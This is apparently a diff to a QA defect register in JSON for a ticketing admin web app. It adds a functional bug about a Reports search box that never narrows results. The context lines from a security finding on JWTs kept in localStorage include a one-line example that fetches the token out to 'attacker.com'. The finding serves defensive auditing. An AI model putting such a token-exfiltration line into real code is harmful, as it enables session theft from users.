@@ -317,5 +317,23 @@
     "actual": "The JWT access token is stored in plain localStorage under the key 'ttdc_token' (confirmed live for both Super Admin and Sub Admin sessions), fully readable by any JavaScript executing on the page — including injected/third-party script, if any XSS vector ever exists elsewhere in the app.",
     "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. Recommend migrating to httpOnly, Secure, SameSite cookies for session storage. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts.",
     "devNote": "Retested 2026-12-15 as part of the full security suite (tests/rbac/session-token-handling.spec.ts, all 6 tests passing) — still reproduces, no architecture change here. Left Open; this is a recommendation for a future hardening pass, not a quick fix."
+  },
+  {
+    "id": "DEF-019",
+    "title": "Reports > Transactions search box never narrows rows for real matching text — only an empty result works",
+    "module": "Reports (Transactions)",
+    "linkedTests": ["tests/super-admin/reports.spec.ts"],
+    "severity": "Major",
+    "priority": "High",
+    "status": "Open",
+    "steps": [
+      "Go to /sa/reports (Transactions tab, default Date range = today) with at least 2 transactions present for today",
+      "Note a real ticket number, visitor-name fragment, or other value visible in the table",
+      "Type that exact value (or any correct substring of it, e.g. just the ticket's numeric suffix) into the Search box"
+    ],
+    "expected": "The table should narrow to only the row(s) matching the search text — confirmed this IS how the box is meant to work, since typing a deliberately non-matching nonsense string (e.g. \"zzz-no-such-ticket-zzz\") correctly returns 0 rows and a \"No transactions\" message.",
+    "actual": "For every REAL, currently-visible value tried (a full ticket number, 4 different correct substrings of it, e.g. the day-suffix, the counter code, the date segment), the table keeps showing the complete unfiltered row set (confirmed live: 4 rows before and after typing, same 4 rows for 5 different valid search terms in a row) — it only ever narrows to 0 rows for non-matching text, never to the actual matching subset for matching text. Re-verified with real per-character typing (not just .fill()) and a 1-1.5s settle wait each time, ruling out a debounce/timing issue.",
+    "impact": "The search box is effectively non-functional for its core purpose (locating a specific transaction by ticket/visitor/bank ref) — a user searching for a real, present transaction sees the entire day's list instead of the one row they're looking for, with no indication anything went wrong. Only searching for something that doesn't exist behaves correctly (by accident, since \"0 matches\" and \"show nothing\" look the same from a broken client-side filter and a correct one).",
+    "devNote": "Found live 2026-12-16 while building functional coverage for Reports search/filters (tests/super-admin/reports.spec.ts). The adjacent Event filter (a separate combobox + Apply Filters, server-side) narrows correctly — this is isolated to the free-text Search input specifically."
   }
 ]
